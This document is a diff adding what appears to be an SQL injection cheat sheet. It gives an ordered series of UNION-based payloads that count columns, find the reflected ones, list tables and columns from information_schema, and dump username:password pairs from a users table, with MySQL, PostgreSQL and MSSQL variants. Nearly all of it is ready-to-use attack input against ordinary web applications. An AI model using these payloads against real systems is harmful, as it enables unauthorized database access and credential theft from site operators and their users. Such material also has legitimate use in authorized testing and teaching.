@@ -1,0 +1,31 @@
+# SQL injection — UNION-based extraction.
+# Prereq: the query returns results on the page AND you know the column count.
+
+## --- Step 1: find the number of columns (ORDER BY) ---
+' ORDER BY 1-- -
+' ORDER BY 2-- -
+' ORDER BY 3-- -
+# ...increase until you get an error; last working number = column count.
+
+## --- Step 1 alt: find columns with UNION NULLs ---
+' UNION SELECT NULL-- -
+' UNION SELECT NULL,NULL-- -
+' UNION SELECT NULL,NULL,NULL-- -
+
+## --- Step 2: find which columns are reflected (string-compatible) ---
+' UNION SELECT 'a',NULL,NULL-- -
+' UNION SELECT NULL,'a',NULL-- -
+
+## --- Step 3: extract data (MySQL examples; put data in a reflected column) ---
+' UNION SELECT NULL,version(),NULL-- -
+' UNION SELECT NULL,database(),user()-- -
+' UNION SELECT NULL,table_name,NULL FROM information_schema.tables-- -
+' UNION SELECT NULL,column_name,NULL FROM information_schema.columns WHERE table_name='users'-- -
+' UNION SELECT NULL,concat(username,0x3a,password),NULL FROM users-- -
+
+## --- group_concat to pull many rows at once (MySQL) ---
+' UNION SELECT NULL,group_concat(username,0x3a,password SEPARATOR 0x0a),NULL FROM users-- -
+
+## --- PostgreSQL / MSSQL string concat differs ---
+# PostgreSQL: SELECT string_agg(username||':'||password, chr(10)) FROM users
+# MSSQL:      SELECT name FROM sysobjects WHERE xtype='U'  (list tables)
